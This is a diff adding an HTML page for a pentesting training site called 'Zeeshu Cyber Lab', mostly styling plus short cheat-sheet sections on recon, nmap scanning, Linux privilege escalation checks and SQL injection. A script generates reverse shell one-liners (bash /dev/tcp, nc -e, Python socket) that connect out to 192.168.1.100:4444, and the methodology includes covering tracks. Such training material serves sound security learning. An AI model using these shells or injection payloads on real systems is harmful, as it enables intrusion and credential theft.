@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Zeeshu Cyber Lab - Authorized Pentesting Training</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Courier New', monospace;
+            background: linear-gradient(135deg, #0c0c0c 0%, #1a1a2e 50%, #16213e 100%);
+            color: #00ff00;
+            overflow-x: hidden;
+            line-height: 1.6;
+        }
+
+        .header {
+            background: rgba(0,0,0,0.9);
+            padding: 2rem;
+            text-align: center;
+            border-bottom: 3px solid #00ff00;
+            box-shadow: 0 0 20px rgba(0,255,0,0.3);
+        }
+
+        .logo {
+            font-size: 3em;
+            font-weight: bold;
+            background: linear-gradient(45deg, #00ff00, #00ccff, #ff00ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            animation: glitch 2s infinite;
+            text-shadow: 0 0 20px rgba(0,255,0,0.5);
+        }
+
+        @keyframes glitch {
+            0%, 100% { transform: translate(0); }
+            20% { transform: translate(-2px, 2px); }
+            40% { transform: translate(-2px, -2px); }
+            60% { transform: translate(2px, 2px); }
+            80% { transform: translate(2px, -2px); }
+        }
+
+        .disclaimer {
+            background: rgba(255,0,0,0.2);
+            border: 2px solid #ff4444;
+            padding: 1rem;
+            margin: 1rem;
+            border-radius: 10px;
+            font-size: 1.1em;
+        }
+
+        .nav {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 1rem;
+            padding: 2rem;
+            background: rgba(0,0,0,0.7);
+        }
+
+        .nav-btn {
+            padding: 1rem 2rem;
+            background: linear-gradient(45deg, #00ff00, #00ccff);
+            color: #000;
+            text-decoration: none;
+            border-radius: 25px;
+            font-weight: bold;
+            transition: all 0.3s;
+            box-shadow: 0 5px 15px rgba(0,255,0,0.3);
+        }
+
+        .nav-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(0,255,0,0.5);
+        }
+
+        .content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .section {
+            display: none;
+            background: rgba(0,0,0,0.8);
+            margin: 2rem 0;
+            padding: 2rem;
+            border-radius: 15px;
+            border-left: 5px solid #00ff00;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+
+        .section.active {
+            display: block;
+            animation: slideIn 0.5s ease-out;
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateX(-50px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        .section h2 {
+            color: #00ff00;
+            font-size: 2.5em;
+            margin-bottom: 1rem;
+            text-shadow: 0 0 10px #00ff00;
+        }
+
+        .code-block {
+            background: #1a1a1a;
+            border: 1px solid #00ff00;
+            padding: 1.5rem;
+            margin: 1rem 0;
+            border-radius: 10px;
+            overflow-x: auto;
+            font-size: 1rem;
+            position: relative;
+        }
+
+        .code-block::before {
+            content: "$ ";
+            color: #00ff00;
+            position: absolute;
+            left: 1.5rem;
+            top: 1.5rem;
+            font-weight: bold;
+        }
+
+        .terminal-input {
+            color: #00ff00 !important;
+        }
+
+        .terminal-output {
+            color: #ffffff;
+        }
+
+        .demo-container {
+            background: #000;
+            padding: 2rem;
+            border-radius: 10px;
+            margin: 2rem 0;
+            border: 2px solid #00ff00;
+        }
+
+        .btn-copy {
+            position: absolute;
+            top: 1rem;
+            right: 1rem;
+            background: #00ff00;
+            color: #000;
+            border: none;
+            padding: 0.5rem 1rem;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+
+        .btn-copy:hover {
+            background: #00ccff;
+        }
+
+        .warning {
+            background: #ff4444;
+            color: #fff;
+            padding: 1rem;
+            border-radius: 10px;
+            margin: 1rem 0;
+            border-left: 5px solid #ff0000;
+        }
+
+        footer {
+            text-align: center;
+            padding: 2rem;
+            background: rgba(0,0,0,0.9);
+            color: #888;
+            border-top: 2px solid #00ff00;
+        }
+
+        .zeeshu-badge {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: linear-gradient(45deg, #ff00ff, #00ff00);
+            color: #000;
+            padding: 1rem 1.5rem;
+            border-radius: 50px;
+            font-weight: bold;
+            font-size: 1.1em;
+            box-shadow: 0 5px 20px rgba(255,0,255,0.5);
+            z-index: 1000;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+    </style>
+</head>
+<body>
+    <div class="zeeshu-badge">🛡️ Zeeshu Cyber Lab</div>
+    
+    <div class="header">
+        <div class="logo">Zeeshu Cyber Lab</div>
+        <div class="disclaimer">
+            ✅ <strong>AUTHORIZED USE ONLY:</strong> Zeeshu Cyber Lab is for <strong>legitimate cybersecurity professionals</strong> 
+            with explicit written permission. Legal pentesting training only!
+        </div>
+    </div>
+
+    <nav class="nav">
+        <a href="#" class="nav-btn" onclick="showSection('intro')">🏠 Zeeshu Home</a>
+        <a href="#" class="nav-btn" onclick="showSection('recon')">🔍 Recon Lab</a>
+        <a href="#" class="nav-btn" onclick="showSection('scanning')">📡 Scan Lab</a>
+        <a href="#" class="nav-btn" onclick="showSection('exploitation')">💥 Exploit Lab</a>
+        <a href="#" class="nav-btn" onclick="showSection('postexp')">🔒 Post-Exploit Lab</a>
+        <a href="#" class="nav-btn" onclick="showSection('web')">🌐 Web Lab</a>
+    </nav>
+
+    <div class="content">
+        <!-- Introduction -->
+        <div id="intro" class="section active">
+            <h2>🎯 Welcome to Zeeshu Cyber Lab</h2>
+            <p><strong>Zeeshu Cyber Lab</strong> = Professional authorized penetration testing training platform.</p>
+            
+            <div class="warning">
+                ⚠️ <strong>ONLY</strong> test systems you own or have <strong>WRITTEN PERMISSION</strong> for!
+            </div>
+
+            <h3>🛠️ Zeeshu Essential Tools</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre>sudo apt update && sudo apt install -y kali-linux-everything</pre>
+            </div>
+
+            <h3>📋 Zeeshu Pentesting Methodology</h3>
+            <ol>
+                <li><strong>Reconnaissance</strong> - Information gathering</li>
+                <li><strong>Scanning</strong> - Network & vulnerability scanning</li>
+                <li><strong>Gaining Access</strong> - Exploitation</li>
+                <li><strong>Maintaining Access</strong> - Persistence</li>
+                <li><strong>Covering Tracks</strong> - Cleanup</li>
+            </ol>
+        </div>
+
+        <!-- Reconnaissance -->
+        <div id="recon" class="section">
+            <h2>🔍 Zeeshu Recon Lab</h2>
+            <p>Gather intelligence without touching the target.</p>
+
+            <h3>🌐 Zeeshu Passive Recon</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre class="terminal-input">whois target.com
+dig target.com ANY
+nslookup -type=TXT target.com</pre>
+            </div>
+
+            <h3>👥 Zeeshu OSINT Framework</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre>theHarvester -d target.com -l 500 -b google,bing,linkedin</pre>
+            </div>
+        </div>
+
+        <!-- Scanning -->
+        <div id="scanning" class="section">
+            <h2>📡 Zeeshu Scanning Lab</h2>
+
+            <h3>🔌 Zeeshu Nmap Mastery</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre>nmap -sS -sV -sC -O -p- 192.168.1.1
+nmap --script vuln 192.168.1.0/24</pre>
+            </div>
+        </div>
+
+        <!-- Exploitation -->
+        <div id="exploitation" class="section">
+            <h2>💥 Zeeshu Exploitation Lab</h2>
+
+            <h3>🐚 Zeeshu Reverse Shell Lab</h3>
+            <div class="demo-container">
+                <div id="shellDemo"></div>
+                <button onclick="generateShell()">⚡ Generate Shell</button>
+            </div>
+        </div>
+
+        <!-- Post-Exploitation -->
+        <div id="postexp" class="section">
+            <h2>🔒 Zeeshu Post-Exploitation Lab</h2>
+
+            <h3>📊 Zeeshu Privilege Escalation</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre># Linux Privesc
+sudo -l
+find / -perm -4000 2>/dev/null
+linpeas.sh</pre>
+            </div>
+        </div>
+
+        <!-- Web Attacks -->
+        <div id="web" class="section">
+            <h2>🌐 Zeeshu Web Lab</h2>
+
+            <h3>💉 Zeeshu SQL Injection Lab</h3>
+            <div class="code-block">
+                <button class="btn-copy" onclick="copyCode(this)">📋 Copy</button>
+                <pre>' OR 1=1 --
+' UNION SELECT username,password FROM users --</pre>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        <p>© 2026 <strong>Zeeshu Cyber Lab</strong> | Authorized Pentesting Training Only | Stay Legal ⚖️🔒</p>
+    </footer>
+
+    <script>
+        function showSection(sectionId) {
+            document.querySelectorAll('.section').forEach(sec => {
+                sec.classList.remove('active');
+            });
+            document.getElementById(sectionId).classList.add('active');
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function copyCode(button) {
+            const code = button.parentElement.querySelector('pre').textContent;
+            navigator.clipboard.writeText(code).then(() => {
+                const original = button.textContent;
+                button.textContent = '✅ Copied!';
+                setTimeout(() => button.textContent = original, 2000);
+            });
+        }
+
+        function generateShell() {
+            const shells = [
+                `bash -i >& /dev/tcp/192.168.1.100/4444 0>&1`,
+                `nc -e /bin/bash 192.168.1.100 4444`,
+                `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.1.100",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'`
+            ];
+            
+            const demo = document.getElementById('shellDemo');
+            demo.innerHTML = `<div class="code-block"><pre>${shells[Math.floor(Math.random()*shells.length)]}</pre></div>`;
+        }
+    </script>
+</body>
+</html>
